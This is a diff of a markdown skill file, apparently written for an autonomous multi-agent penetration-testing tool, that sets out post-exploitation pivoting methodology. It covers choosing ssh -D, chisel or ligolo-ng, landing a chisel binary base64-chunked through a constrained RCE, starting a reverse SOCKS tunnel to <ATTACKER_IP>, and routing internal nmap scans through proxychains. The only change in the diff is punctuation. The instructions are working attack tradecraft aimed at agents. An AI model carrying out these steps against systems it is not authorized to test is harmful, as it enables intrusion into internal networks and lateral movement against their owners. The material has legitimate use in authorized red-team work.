@@ -4,16 +4,16 @@ description: Turn a foothold into a RELIABLE pivot (SOCKS tunnel + persistent sh
 tags: [exploitation, post_exploit]
 ---
 
-# Pivoting — reliable SOCKS + persistent shell
+# Pivoting - reliable SOCKS + persistent shell
 
 ## When this fires
-You have code-exec on a host that can reach an internal segment your attacker box cannot (dual-homed edge host, DMZ box). STOP routing volume through the stateless RCE — its output truncates and one wave of concurrent requests can kill it. Stand up a persistent tunnel FIRST, register it, then route all internal scans/exploits through it. Use `tunnel_manage action:plan` to generate the filled-in recipe; this skill is the methodology + the fallbacks.
+You have code-exec on a host that can reach an internal segment your attacker box cannot (dual-homed edge host, DMZ box). STOP routing volume through the stateless RCE - its output truncates and one wave of concurrent requests can kill it. Stand up a persistent tunnel FIRST, register it, then route all internal scans/exploits through it. Use `tunnel_manage action:plan` to generate the filled-in recipe; this skill is the methodology + the fallbacks.
 
 ## Decide the tunnel type
-- **`ssh -D` (dynamic SOCKS)** — you have SSH creds/key on the foothold. Simplest, no binary to land. First choice when SSH works.
-- **chisel reverse SOCKS** — no SSH, but you can exec + reach your attacker IP outbound. Land one static binary, get a full SOCKS5. Default for a web/RCE foothold.
-- **ligolo-ng** — you need a full route (not just SOCKS) or nested/multi-hop pivots. Route-based (tun iface), cleanest for deep internal work.
-- Reverse shell alone is NOT a pivot — it gives exec, not network reach. Convert to one of the above for internal scanning.
+- **`ssh -D` (dynamic SOCKS)** - you have SSH creds/key on the foothold. Simplest, no binary to land. First choice when SSH works.
+- **chisel reverse SOCKS** - no SSH, but you can exec + reach your attacker IP outbound. Land one static binary, get a full SOCKS5. Default for a web/RCE foothold.
+- **ligolo-ng** - you need a full route (not just SOCKS) or nested/multi-hop pivots. Route-based (tun iface), cleanest for deep internal work.
+- Reverse shell alone is NOT a pivot - it gives exec, not network reach. Convert to one of the above for internal scanning.
 
 ## Land the binary through a constrained RCE (the make-or-break)
 An egress-restricted / curl-less foothold whose RCE truncates output CANNOT `wget` chisel. Stage it base64-chunked:
@@ -36,7 +36,7 @@ for f in /tmp/ch_*; do <RCE> "echo -n $(cat "$f") >> /tmp/chisel.b64"; done
 
 ## Stand it up
 ```
-# chisel reverse SOCKS — attacker side:
+# chisel reverse SOCKS - attacker side:
 chisel server --reverse --port 8000 --socks5
 # foothold side (after staging):
 /tmp/chisel client <ATTACKER_IP>:8000 R:9050:socks &
@@ -49,12 +49,12 @@ sshpass -p '<pw>' ssh -D 9050 <user>@<foothold> -N -f      # or -i key
 printf 'strict_chain\n[ProxyList]\nsocks5 127.0.0.1 9050\n' > /tmp/pc.conf
 proxychains4 -q -f /tmp/pc.conf nmap -sT -Pn -n -p 22,80,445 <internal-host>   # a hit = tunnel UP
 ```
-Then `tunnel_manage action:register` (record pid + local_port) so sibling agents route via `state_query sessions`. Re-`healthcheck` periodically — a dead tunnel silently swallows traffic.
+Then `tunnel_manage action:register` (record pid + local_port) so sibling agents route via `state_query sessions`. Re-`healthcheck` periodically - a dead tunnel silently swallows traffic.
 
 ## Route internal work through it
 - All internal nmap/curl/exploit: `proxychains4 -q -f /tmp/pc.conf <cmd>` (SOCKS types) or just target the routed subnet (ligolo).
 - `nmap` over SOCKS must be `-sT -Pn` (connect scan; SYN/ping need raw sockets the proxy can't carry).
-- SERIALIZE heavy work through one foothold — don't fan out concurrent agents onto a single tunnel/RCE (it can crash the host).
+- SERIALIZE heavy work through one foothold - don't fan out concurrent agents onto a single tunnel/RCE (it can crash the host).
 
 ## Pitfalls
 - Pushing a multi-line/binary payload through a truncating RCE without staging → corrupt binary, hours lost. Always chunk+verify.
